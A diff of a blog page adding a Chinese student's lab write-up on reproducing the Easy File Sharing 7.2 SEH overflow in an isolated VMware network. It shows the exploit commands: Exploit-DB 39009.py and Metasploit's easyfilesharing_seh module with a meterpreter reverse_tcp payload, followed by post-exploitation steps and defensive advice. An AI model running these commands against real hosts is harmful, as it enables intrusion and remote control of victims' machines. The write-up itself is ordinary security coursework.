@@ -71,6 +71,112 @@
       <div class="outer">
         <section id="main">
   
+    <article id="post-第六次作业：Easy File Sharing 漏洞复现" class="h-entry article article-type-post" itemprop="blogPost" itemscope itemtype="https://schema.org/BlogPosting">
+  <div class="article-meta">
+    <a href="/2026/12/06/%E7%AC%AC%E5%85%AD%E6%AC%A1%E4%BD%9C%E4%B8%9A%EF%BC%9AEasy%20File%20Sharing%20%E6%BC%8F%E6%B4%9E%E5%A4%8D%E7%8E%B0/" class="article-date">
+  <time class="dt-published" datetime="2026-12-05T17:30:00.000Z" itemprop="datePublished">2026-12-06</time>
+</a>
+    
+  </div>
+  <div class="article-inner">
+    
+    
+      <header class="article-header">
+        
+  
+    <h1 itemprop="name">
+      <a class="p-name article-title" href="/2026/12/06/%E7%AC%AC%E5%85%AD%E6%AC%A1%E4%BD%9C%E4%B8%9A%EF%BC%9AEasy%20File%20Sharing%20%E6%BC%8F%E6%B4%9E%E5%A4%8D%E7%8E%B0/">第六次作业：Easy File Sharing 漏洞复现（PPT 与课本 7.4）</a>
+    </h1>
+  
+
+      </header>
+    
+    <div class="e-content article-entry" itemprop="articleBody">
+      
+        <p>这次作业分两部分，第一部分把 PPT 里的 Easy File Sharing Web Server 流程复现一遍，包括安装靶机、Nmap 扫描、searchsploit 查漏洞、浏览器访问登录页，以及用 Python 脚本触发软件的溢出漏洞；第二部分按课本 7.4 节，用 Metasploit 的 <code>easyfilesharing_seh</code> 模块拿到 Windows 的 meterpreter 会话，整个实验都在自己的物理机和 Kali 虚拟机里完成，靶机只监听 VMware 的 VMnet8 网段，没有对公网开放。</p>
+<h2 id="一、实验环境"><a href="#一、实验环境" class="headerlink" title="一、实验环境"></a>一、实验环境</h2><table>
+<thead>
+<tr>
+<th>角色</th>
+<th>系统 &#x2F; 工具</th>
+<th>地址</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>攻击端</td>
+<td>Kali Linux 虚拟机（VMware，NAT）</td>
+<td>192.168.196.130</td>
+</tr>
+<tr>
+<td>靶机</td>
+<td>Windows 11 物理机</td>
+<td>192.168.196.1（VMnet8）</td>
+</tr>
+<tr>
+<td>靶机服务</td>
+<td>Easy File Sharing Web Server 7.2</td>
+<td><code>http://192.168.196.1:8000/</code></td>
+</tr>
+<tr>
+<td>主要工具</td>
+<td>nmap、searchsploit、msfconsole</td>
+<td>—</td>
+</tr>
+</tbody></table>
+<p>物理机和 Kali 都接在 VMware 的 VMnet8 上，Kali 的地址用 <code>ip a</code> 查出来是 <code>192.168.196.130/24</code>，物理机的 <code>192.168.196.1</code> 就是 VMnet8 虚拟网卡，两边先 ping 一下，确认网络是通的。</p>
+<p><img src="/images/%E7%AC%AC%E5%85%AD%E6%AC%A1%E4%BD%9C%E4%B8%9A/00-kali-ip.png" alt="Kali 的地址"></p>
+<h2 id="二、搭建靶机"><a href="#二、搭建靶机" class="headerlink" title="二、搭建靶机"></a>二、搭建靶机</h2><p>Easy File Sharing Web Server 是一款很小的 Windows 文件共享 HTTP 服务，7.2 版本在 2015 年被发现存在远程溢出漏洞，Metasploit 和 Exploit-DB 都收录了对应的利用代码，安装包可以直接从 Exploit-DB 的应用仓库下载。</p>
+<p>安装时在物理机 D 盘新建了 <code>D:\lab6</code> 目录，把服务装在 <code>D:\lab6\EFS</code>，端口改成 8000，避开系统自带的 IIS，然后在防火墙放行 8000 入站，启动 <code>fsws.exe</code>，在注册窗口点 <code>Try it!</code> 进入试用模式，状态栏显示 <code>[Web Server is online]</code>，说明服务已经起来了。</p>
+<p><img src="/images/%E7%AC%AC%E5%85%AD%E6%AC%A1%E4%BD%9C%E4%B8%9A/00-efs-server.png" alt="Easy File Sharing 工作界面"></p>
+<h2 id="三、PPT-部分复现"><a href="#三、PPT-部分复现" class="headerlink" title="三、PPT 部分复现"></a>三、PPT 部分复现</h2><h3 id="3-1-Nmap-扫描"><a href="#3-1-Nmap-扫描" class="headerlink" title="3.1 Nmap 扫描"></a>3.1 Nmap 扫描</h3><p>在 Kali 里执行 <code>nmap -sV 192.168.196.1</code>，完整扫描大约两三分钟，结果里 8000 端口显示为 <code>Easy File Sharing Web Server httpd 6.9</code>，说明目标主机上确实运行着这套软件；nmap 的指纹库把这个 banner 一直标成 6.9，实际版本是 7.2，不影响后面的利用。</p>
+<p><img src="/images/%E7%AC%AC%E5%85%AD%E6%AC%A1%E4%BD%9C%E4%B8%9A/01-nmap.png" alt="Nmap 扫描结果"></p>
+<h3 id="3-2-searchsploit-查找漏洞"><a href="#3-2-searchsploit-查找漏洞" class="headerlink" title="3.2 searchsploit 查找漏洞"></a>3.2 searchsploit 查找漏洞</h3><p>接着用 <code>searchsploit easy file sharing</code> 查本地漏洞库，7.2 相关的条目很多，PPT 里用的是 <code>windows/remote/39009.py</code>，它是 HEAD 请求的 SEH 溢出；课本 7.4 用的是 Metasploit 的 <code>easyfilesharing_seh</code> 模块，两者对应的是同一个软件漏洞。</p>
+<p><img src="/images/%E7%AC%AC%E5%85%AD%E6%AC%A1%E4%BD%9C%E4%B8%9A/02-searchsploit.png" alt="searchsploit 结果"></p>
+<h3 id="3-3-访问登录页"><a href="#3-3-访问登录页" class="headerlink" title="3.3 访问登录页"></a>3.3 访问登录页</h3><p>在 Kali 的 Firefox 里打开 <code>http://192.168.196.1:8000/</code>，页面标题是 <code>Login - powered by Easy File Sharing Web Server</code>，中间是用户名和密码输入框，也可以点 <code>login as a guest</code> 以游客身份登录，这就是 PPT 里展示的登录界面。</p>
+<p><img src="/images/%E7%AC%AC%E5%85%AD%E6%AC%A1%E4%BD%9C%E4%B8%9A/03-efs-login.png" alt="EFS 登录页"></p>
+<h3 id="3-4-用-Python-脚本触发溢出"><a href="#3-4-用-Python-脚本触发溢出" class="headerlink" title="3.4 用 Python 脚本触发溢出"></a>3.4 用 Python 脚本触发溢出</h3><p>Kali 2026 默认的 <code>python</code> 已经是 Python 3，而 39009.py 是 Python 2 脚本，所以显式用 <code>python2</code> 执行：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">python2 /usr/share/exploitdb/exploits/windows/remote/39009.py 192.168.196.1 8000</span><br></pre></td></tr></table></figure>
+
+<p>脚本先打印 <code>Connecting to: 192.168.196.1:8000</code>，发完超长 HEAD 请求后再打印 <code>Done...</code>，这时 EFS 进程已经被打崩，浏览器刷新会连接失败。39009.py 里的 shellcode 原本是给 Windows XP 的 calc 用的，在 Windows 11 上一般不会弹出计算器，但溢出本身仍然成立，服务进程会直接退出，这就是 PPT 里说的“无法阻挡、本身漏洞”。</p>
+<p><img src="/images/%E7%AC%AC%E5%85%AD%E6%AC%A1%E4%BD%9C%E4%B8%9A/04-python-39009.png" alt="python 脚本执行结果"></p>
+<p>服务崩溃以后，在物理机上重新运行 <code>fsws.exe</code>，点 <code>Try it!</code> 重新启动，后面的 Metasploit 部分需要服务在线。</p>
+<h2 id="四、课本-7-4-复现"><a href="#四、课本-7-4-复现" class="headerlink" title="四、课本 7.4 复现"></a>四、课本 7.4 复现</h2><h3 id="4-1-搜索模块"><a href="#4-1-搜索模块" class="headerlink" title="4.1 搜索模块"></a>4.1 搜索模块</h3><p>在 Kali 里启动 <code>msfconsole -q</code>，进入 <code>msf &gt;</code> 提示符后执行 <code>search EasyFileSharing</code>，可以找到 <code>exploit/windows/http/easyfilesharing_seh</code>，这个模块是 2015 年底发布的，正好对应 Easy File Sharing 7.2 的 SEH 溢出。</p>
+<p><img src="/images/%E7%AC%AC%E5%85%AD%E6%AC%A1%E4%BD%9C%E4%B8%9A/05-msf-search.png" alt="msf 搜索模块"></p>
+<h3 id="4-2-查看模块参数"><a href="#4-2-查看模块参数" class="headerlink" title="4.2 查看模块参数"></a>4.2 查看模块参数</h3><p><code>use exploit/windows/http/easyfilesharing_seh</code> 选中模块，再 <code>show options</code> 查看参数，模块本身只需要 <code>RHOSTS</code> 和 <code>RPORT</code> 两个值；默认载荷是 <code>windows/meterpreter/reverse_tcp</code>，攻击目标只有 <code>Easy File Sharing 7.2 HTTP</code> 一个。</p>
+<p><img src="/images/%E7%AC%AC%E5%85%AD%E6%AC%A1%E4%BD%9C%E4%B8%9A/06-msf-options.png" alt="查看模块参数"></p>
+<h3 id="4-3-设置载荷和参数"><a href="#4-3-设置载荷和参数" class="headerlink" title="4.3 设置载荷和参数"></a>4.3 设置载荷和参数</h3><p>按课本的流程依次设置：</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line">set payload windows/meterpreter/reverse_tcp</span><br><span class="line">set lhost 192.168.196.130</span><br><span class="line">set rhost 192.168.196.1</span><br><span class="line">set rport 8000</span><br><span class="line">show options</span><br></pre></td></tr></table></figure>
+
+<p>LHOST 填 Kali 的地址，RHOST 填 Windows 靶机，RPORT 填 EFS 实际监听的 8000，检查无误后就可以执行攻击。</p>
+<p><img src="/images/%E7%AC%AC%E5%85%AD%E6%AC%A1%E4%BD%9C%E4%B8%9A/07-msf-set.png" alt="设置攻击参数"></p>
+<h3 id="4-4-执行攻击"><a href="#4-4-执行攻击" class="headerlink" title="4.4 执行攻击"></a>4.4 执行攻击</h3><p>输入 <code>exploit</code> 后，Kali 先在 4444 端口启动反向处理程序，再向靶机 8000 端口发送溢出数据，随后把 meterpreter 的 stage 推过去，看到 <code>Meterpreter session 1 opened</code> 就说明会话建立成功，提示符也会变成 <code>meterpreter &gt;</code>。</p>
+<p><img src="/images/%E7%AC%AC%E5%85%AD%E6%AC%A1%E4%BD%9C%E4%B8%9A/08-msf-meterpreter.png" alt="拿到 meterpreter 会话"></p>
+<h3 id="4-5-验证会话"><a href="#4-5-验证会话" class="headerlink" title="4.5 验证会话"></a>4.5 验证会话</h3><p>在 meterpreter 里执行 <code>sysinfo</code>，返回目标系统是 Windows 11 24H2+（Build 26300），架构 x64，当前 meterpreter 是 x86&#x2F;windows；执行 <code>getuid</code>，返回 <code>ELEVEN\hxy21</code>，说明会话以当前登录用户权限运行；执行 <code>screenshot</code>，meterpreter 会把目标桌面截图保存到 Kali 的 <code>/root/</code> 目录。</p>
+<p><img src="/images/%E7%AC%AC%E5%85%AD%E6%AC%A1%E4%BD%9C%E4%B8%9A/09-msf-sysinfo.png" alt="sysinfo 结果"></p>
+<p><img src="/images/%E7%AC%AC%E5%85%AD%E6%AC%A1%E4%BD%9C%E4%B8%9A/10-msf-getuid.png" alt="getuid 与 screenshot"></p>
+<p>打开这张截图，可以看到 Easy File Sharing 正在 8000 端口运行，旁边还有物理机上的其他窗口，说明会话控制的确实是真实主机，而不是一个空壳。</p>
+<p><img src="/images/%E7%AC%AC%E5%85%AD%E6%AC%A1%E4%BD%9C%E4%B8%9A/11-target-screenshot.jpg" alt="被控端桌面截图"></p>
+<h2 id="五、总结"><a href="#五、总结" class="headerlink" title="五、总结"></a>五、总结</h2><p>这次复现的核心是 Easy File Sharing 7.2 的 SEH 溢出，软件用 32 位编写，模块没有开启 ASLR 和 DEP 保护，攻击者发送一段超长请求就能覆盖异常处理链，从而劫持程序执行流；Metasploit 的模块把这一步做成了自动化利用，拿到会话后就能远程执行命令、截屏、上传文件。</p>
+<p>从防御角度看，这类老软件最好的处理方式是升级或替换，如果必须使用，至少要限制访问来源、放在内网或跳板机后面，同时开启防火墙和入侵检测，及时关注 exploit-db 和厂商的漏洞公告；对个人电脑来说，不要随意安装来源不明的旧版共享软件，安装后也要避免把服务直接暴露在公网。</p>
+<p>实验结束后我已经把 EFS 服务、临时防火墙规则和 Defender 排除项都清理掉，Kali 里临时开启的 SSH 也关掉了，物理机上只保留了 <code>D:\lab6\EFS</code> 的安装目录，方便以后复查。</p>
+
+      
+    </div>
+    <footer class="article-footer">
+      <a data-url="http://example.com/2026/12/06/%E7%AC%AC%E5%85%AD%E6%AC%A1%E4%BD%9C%E4%B8%9A%EF%BC%9AEasy%20File%20Sharing%20%E6%BC%8F%E6%B4%9E%E5%A4%8D%E7%8E%B0/" data-id="cuidtRanm2lc5eWaZliWBHzIr" data-title="第六次作业：Easy File Sharing 漏洞复现（PPT 与课本 7.4）" class="article-share-link"><span class="fa fa-share">Share</span></a>
+      
+      
+      
+  <ul class="article-tag-list" itemprop="keywords"><li class="article-tag-list-item"><a class="article-tag-list-link" href="/tags/Easy-File-Sharing/" rel="tag">Easy File Sharing</a></li><li class="article-tag-list-item"><a class="article-tag-list-link" href="/tags/Metasploit/" rel="tag">Metasploit</a></li><li class="article-tag-list-item"><a class="article-tag-list-link" href="/tags/nmap/" rel="tag">nmap</a></li><li class="article-tag-list-item"><a class="article-tag-list-link" href="/tags/%E6%B8%97%E9%80%8F%E6%B5%8B%E8%AF%95/" rel="tag">渗透测试</a></li><li class="article-tag-list-item"><a class="article-tag-list-link" href="/tags/%E6%BC%8F%E6%B4%9E%E5%A4%8D%E7%8E%B0/" rel="tag">漏洞复现</a></li></ul>
+
+    </footer>
+  </div>
+  
+</article>
+
+
+
+  
     <article id="post-pikachu靶场：Burt Force(暴力破解漏洞)" class="h-entry article article-type-post" itemprop="blogPost" itemscope itemtype="https://schema.org/BlogPosting">
   <div class="article-meta">
     <a href="/2026/12/01/pikachu%E9%9D%B6%E5%9C%BA%EF%BC%9ABurt%20Force(%E6%9A%B4%E5%8A%9B%E7%A0%B4%E8%A7%A3%E6%BC%8F%E6%B4%9E)/" class="article-date">
@@ -1390,7 +1496,7 @@
   <div class="widget-wrap">
     <h3 class="widget-title">Tags</h3>
     <div class="widget">
-      <ul class="tag-list" itemprop="keywords"><li class="tag-list-item"><a class="tag-list-link" href="/tags/Burp-Suite/" rel="tag">Burp Suite</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/CVE-2011-2523/" rel="tag">CVE-2011-2523</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/HTTP/" rel="tag">HTTP</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/Intruder/" rel="tag">Intruder</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/Meterpreter/" rel="tag">Meterpreter</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/Pikachu/" rel="tag">Pikachu</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/Python/" rel="tag">Python</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/QQ/" rel="tag">QQ</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/Wireshark/" rel="tag">Wireshark</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/ZoomEye/" rel="tag">ZoomEye</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/curl/" rel="tag">curl</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/msfvenom/" rel="tag">msfvenom</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/vsftpd/" rel="tag">vsftpd</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/%E4%B8%80%E5%8F%A5%E8%AF%9D%E6%9C%A8%E9%A9%AC/" rel="tag">一句话木马</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/%E4%BF%A1%E6%81%AF%E6%94%B6%E9%9B%86/" rel="tag">信息收集</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/%E5%91%BD%E4%BB%A4%E8%A1%8C/" rel="tag">命令行</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/%E5%AD%90%E5%9F%9F%E5%90%8D%E6%94%B6%E9%9B%86/" rel="tag">子域名收集</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/%E5%BE%AE%E6%AD%A5%E6%B2%99%E7%AE%B1/" rel="tag">微步沙箱</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/%E6%8E%A5%E5%8F%A3%E8%B0%83%E8%AF%95/" rel="tag">接口调试</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/%E6%9A%B4%E5%8A%9B%E7%A0%B4%E8%A7%A3/" rel="tag">暴力破解</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/%E6%B5%81%E9%87%8F%E5%88%86%E6%9E%90/" rel="tag">流量分析</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/%E6%BC%8F%E6%B4%9E%E5%88%86%E6%9E%90/" rel="tag">漏洞分析</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/%E7%AD%89%E4%BF%9D2-0/" rel="tag">等保2.0</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/%E7%AD%89%E7%BA%A7%E4%BF%9D%E6%8A%A4/" rel="tag">等级保护</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/%E7%BD%91%E7%BB%9C%E5%AE%89%E5%85%A8/" rel="tag">网络安全</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/%E7%BD%91%E7%BB%9C%E7%A9%BA%E9%97%B4%E6%B5%8B%E7%BB%98/" rel="tag">网络空间测绘</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/%E8%9A%81%E5%89%91/" rel="tag">蚁剑</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/%E9%9A%90%E7%A7%81%E4%BF%9D%E6%8A%A4/" rel="tag">隐私保护</a></li></ul>
+      <ul class="tag-list" itemprop="keywords"><li class="tag-list-item"><a class="tag-list-link" href="/tags/Burp-Suite/" rel="tag">Burp Suite</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/CVE-2011-2523/" rel="tag">CVE-2011-2523</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/Easy-File-Sharing/" rel="tag">Easy File Sharing</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/HTTP/" rel="tag">HTTP</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/Intruder/" rel="tag">Intruder</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/Metasploit/" rel="tag">Metasploit</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/Meterpreter/" rel="tag">Meterpreter</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/Pikachu/" rel="tag">Pikachu</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/Python/" rel="tag">Python</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/QQ/" rel="tag">QQ</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/Wireshark/" rel="tag">Wireshark</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/ZoomEye/" rel="tag">ZoomEye</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/curl/" rel="tag">curl</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/msfvenom/" rel="tag">msfvenom</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/nmap/" rel="tag">nmap</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/vsftpd/" rel="tag">vsftpd</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/%E4%B8%80%E5%8F%A5%E8%AF%9D%E6%9C%A8%E9%A9%AC/" rel="tag">一句话木马</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/%E4%BF%A1%E6%81%AF%E6%94%B6%E9%9B%86/" rel="tag">信息收集</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/%E5%91%BD%E4%BB%A4%E8%A1%8C/" rel="tag">命令行</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/%E5%AD%90%E5%9F%9F%E5%90%8D%E6%94%B6%E9%9B%86/" rel="tag">子域名收集</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/%E5%BE%AE%E6%AD%A5%E6%B2%99%E7%AE%B1/" rel="tag">微步沙箱</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/%E6%8E%A5%E5%8F%A3%E8%B0%83%E8%AF%95/" rel="tag">接口调试</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/%E6%9A%B4%E5%8A%9B%E7%A0%B4%E8%A7%A3/" rel="tag">暴力破解</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/%E6%B5%81%E9%87%8F%E5%88%86%E6%9E%90/" rel="tag">流量分析</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/%E6%B8%97%E9%80%8F%E6%B5%8B%E8%AF%95/" rel="tag">渗透测试</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/%E6%BC%8F%E6%B4%9E%E5%88%86%E6%9E%90/" rel="tag">漏洞分析</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/%E6%BC%8F%E6%B4%9E%E5%A4%8D%E7%8E%B0/" rel="tag">漏洞复现</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/%E7%AD%89%E4%BF%9D2-0/" rel="tag">等保2.0</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/%E7%AD%89%E7%BA%A7%E4%BF%9D%E6%8A%A4/" rel="tag">等级保护</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/%E7%BD%91%E7%BB%9C%E5%AE%89%E5%85%A8/" rel="tag">网络安全</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/%E7%BD%91%E7%BB%9C%E7%A9%BA%E9%97%B4%E6%B5%8B%E7%BB%98/" rel="tag">网络空间测绘</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/%E8%9A%81%E5%89%91/" rel="tag">蚁剑</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/%E9%9A%90%E7%A7%81%E4%BF%9D%E6%8A%A4/" rel="tag">隐私保护</a></li></ul>
     </div>
   </div>
 
@@ -1400,7 +1506,7 @@
   <div class="widget-wrap">
     <h3 class="widget-title">Tag Cloud</h3>
     <div class="widget tagcloud">
-      <a href="/tags/Burp-Suite/" style="font-size: 10px;">Burp Suite</a> <a href="/tags/CVE-2011-2523/" style="font-size: 10px;">CVE-2011-2523</a> <a href="/tags/HTTP/" style="font-size: 15px;">HTTP</a> <a href="/tags/Intruder/" style="font-size: 10px;">Intruder</a> <a href="/tags/Meterpreter/" style="font-size: 10px;">Meterpreter</a> <a href="/tags/Pikachu/" style="font-size: 15px;">Pikachu</a> <a href="/tags/Python/" style="font-size: 10px;">Python</a> <a href="/tags/QQ/" style="font-size: 10px;">QQ</a> <a href="/tags/Wireshark/" style="font-size: 10px;">Wireshark</a> <a href="/tags/ZoomEye/" style="font-size: 10px;">ZoomEye</a> <a href="/tags/curl/" style="font-size: 10px;">curl</a> <a href="/tags/msfvenom/" style="font-size: 10px;">msfvenom</a> <a href="/tags/vsftpd/" style="font-size: 10px;">vsftpd</a> <a href="/tags/%E4%B8%80%E5%8F%A5%E8%AF%9D%E6%9C%A8%E9%A9%AC/" style="font-size: 10px;">一句话木马</a> <a href="/tags/%E4%BF%A1%E6%81%AF%E6%94%B6%E9%9B%86/" style="font-size: 10px;">信息收集</a> <a href="/tags/%E5%91%BD%E4%BB%A4%E8%A1%8C/" style="font-size: 10px;">命令行</a> <a href="/tags/%E5%AD%90%E5%9F%9F%E5%90%8D%E6%94%B6%E9%9B%86/" style="font-size: 10px;">子域名收集</a> <a href="/tags/%E5%BE%AE%E6%AD%A5%E6%B2%99%E7%AE%B1/" style="font-size: 10px;">微步沙箱</a> <a href="/tags/%E6%8E%A5%E5%8F%A3%E8%B0%83%E8%AF%95/" style="font-size: 10px;">接口调试</a> <a href="/tags/%E6%9A%B4%E5%8A%9B%E7%A0%B4%E8%A7%A3/" style="font-size: 10px;">暴力破解</a> <a href="/tags/%E6%B5%81%E9%87%8F%E5%88%86%E6%9E%90/" style="font-size: 10px;">流量分析</a> <a href="/tags/%E6%BC%8F%E6%B4%9E%E5%88%86%E6%9E%90/" style="font-size: 10px;">漏洞分析</a> <a href="/tags/%E7%AD%89%E4%BF%9D2-0/" style="font-size: 10px;">等保2.0</a> <a href="/tags/%E7%AD%89%E7%BA%A7%E4%BF%9D%E6%8A%A4/" style="font-size: 10px;">等级保护</a> <a href="/tags/%E7%BD%91%E7%BB%9C%E5%AE%89%E5%85%A8/" style="font-size: 20px;">网络安全</a> <a href="/tags/%E7%BD%91%E7%BB%9C%E7%A9%BA%E9%97%B4%E6%B5%8B%E7%BB%98/" style="font-size: 10px;">网络空间测绘</a> <a href="/tags/%E8%9A%81%E5%89%91/" style="font-size: 10px;">蚁剑</a> <a href="/tags/%E9%9A%90%E7%A7%81%E4%BF%9D%E6%8A%A4/" style="font-size: 10px;">隐私保护</a>
+      <a href="/tags/Burp-Suite/" style="font-size: 10px;">Burp Suite</a> <a href="/tags/CVE-2011-2523/" style="font-size: 10px;">CVE-2011-2523</a> <a href="/tags/Easy-File-Sharing/" style="font-size: 10px;">Easy File Sharing</a> <a href="/tags/HTTP/" style="font-size: 15px;">HTTP</a> <a href="/tags/Intruder/" style="font-size: 10px;">Intruder</a> <a href="/tags/Metasploit/" style="font-size: 10px;">Metasploit</a> <a href="/tags/Meterpreter/" style="font-size: 10px;">Meterpreter</a> <a href="/tags/Pikachu/" style="font-size: 15px;">Pikachu</a> <a href="/tags/Python/" style="font-size: 10px;">Python</a> <a href="/tags/QQ/" style="font-size: 10px;">QQ</a> <a href="/tags/Wireshark/" style="font-size: 10px;">Wireshark</a> <a href="/tags/ZoomEye/" style="font-size: 10px;">ZoomEye</a> <a href="/tags/curl/" style="font-size: 10px;">curl</a> <a href="/tags/msfvenom/" style="font-size: 10px;">msfvenom</a> <a href="/tags/nmap/" style="font-size: 10px;">nmap</a> <a href="/tags/vsftpd/" style="font-size: 10px;">vsftpd</a> <a href="/tags/%E4%B8%80%E5%8F%A5%E8%AF%9D%E6%9C%A8%E9%A9%AC/" style="font-size: 10px;">一句话木马</a> <a href="/tags/%E4%BF%A1%E6%81%AF%E6%94%B6%E9%9B%86/" style="font-size: 10px;">信息收集</a> <a href="/tags/%E5%91%BD%E4%BB%A4%E8%A1%8C/" style="font-size: 10px;">命令行</a> <a href="/tags/%E5%AD%90%E5%9F%9F%E5%90%8D%E6%94%B6%E9%9B%86/" style="font-size: 10px;">子域名收集</a> <a href="/tags/%E5%BE%AE%E6%AD%A5%E6%B2%99%E7%AE%B1/" style="font-size: 10px;">微步沙箱</a> <a href="/tags/%E6%8E%A5%E5%8F%A3%E8%B0%83%E8%AF%95/" style="font-size: 10px;">接口调试</a> <a href="/tags/%E6%9A%B4%E5%8A%9B%E7%A0%B4%E8%A7%A3/" style="font-size: 10px;">暴力破解</a> <a href="/tags/%E6%B5%81%E9%87%8F%E5%88%86%E6%9E%90/" style="font-size: 10px;">流量分析</a> <a href="/tags/%E6%B8%97%E9%80%8F%E6%B5%8B%E8%AF%95/" style="font-size: 10px;">渗透测试</a> <a href="/tags/%E6%BC%8F%E6%B4%9E%E5%88%86%E6%9E%90/" style="font-size: 10px;">漏洞分析</a> <a href="/tags/%E6%BC%8F%E6%B4%9E%E5%A4%8D%E7%8E%B0/" style="font-size: 10px;">漏洞复现</a> <a href="/tags/%E7%AD%89%E4%BF%9D2-0/" style="font-size: 10px;">等保2.0</a> <a href="/tags/%E7%AD%89%E7%BA%A7%E4%BF%9D%E6%8A%A4/" style="font-size: 10px;">等级保护</a> <a href="/tags/%E7%BD%91%E7%BB%9C%E5%AE%89%E5%85%A8/" style="font-size: 20px;">网络安全</a> <a href="/tags/%E7%BD%91%E7%BB%9C%E7%A9%BA%E9%97%B4%E6%B5%8B%E7%BB%98/" style="font-size: 10px;">网络空间测绘</a> <a href="/tags/%E8%9A%81%E5%89%91/" style="font-size: 10px;">蚁剑</a> <a href="/tags/%E9%9A%90%E7%A7%81%E4%BF%9D%E6%8A%A4/" style="font-size: 10px;">隐私保护</a>
     </div>
   </div>
 
@@ -1422,6 +1528,10 @@
       <ul>
         
           <li>
+            <a href="/2026/12/06/%E7%AC%AC%E5%85%AD%E6%AC%A1%E4%BD%9C%E4%B8%9A%EF%BC%9AEasy%20File%20Sharing%20%E6%BC%8F%E6%B4%9E%E5%A4%8D%E7%8E%B0/">第六次作业：Easy File Sharing 漏洞复现（PPT 与课本 7.4）</a>
+          </li>
+        
+          <li>
             <a href="/2026/12/01/pikachu%E9%9D%B6%E5%9C%BA%EF%BC%9ABurt%20Force(%E6%9A%B4%E5%8A%9B%E7%A0%B4%E8%A7%A3%E6%BC%8F%E6%B4%9E)/">pikachu靶场：Burt Force(暴力破解漏洞)</a>
           </li>
         
@@ -1435,10 +1545,6 @@
         
           <li>
             <a href="/2026/11/09/%E7%AC%AC%E5%9B%9B%E6%AC%A1%E4%BD%9C%E4%B8%9A%EF%BC%9ACurl%E7%9A%84%E4%BD%BF%E7%94%A8/">第四次作业：Curl的使用</a>
-          </li>
-        
-          <li>
-            <a href="/2026/11/02/%E7%AC%AC%E4%B8%89%E6%AC%A1%E4%BD%9C%E4%B8%9A%EF%BC%9A%E5%85%B3%E4%BA%8EZoomEye/">第三次作业：关于ZoomEye</a>
           </li>
         
       </ul>
